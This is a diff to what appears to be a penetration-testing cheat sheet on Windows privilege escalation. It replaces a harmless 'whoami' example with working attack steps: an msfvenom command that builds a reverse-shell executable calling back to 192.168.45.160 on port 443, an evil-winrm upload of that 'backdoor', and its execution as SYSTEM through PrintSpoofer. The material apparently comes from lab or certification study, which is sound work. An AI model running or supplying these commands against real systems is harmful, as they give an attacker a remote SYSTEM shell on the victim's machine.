@@ -439,9 +439,16 @@ Interactive shell in current window:
 .\PrintSpoofer64.exe -i -c cmd
 ```
 
-Or spawn a SYSTEM command prompt:
+**USING EVIL-WINRM**
+```bash
+# Create backdoor on kali
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.45.160 LPORT=443 -f exe -o malicious.exe
+```
+
 ```cmd
-.\PrintSpoofer64.exe -c "cmd /c whoami"
+upload malicious.exe  # Evil-winrm specialty
+
+.\PrintSpoofer64.exe -c "malicious.exe"
 ```
 
 **Step 3 — Verify you're SYSTEM:**
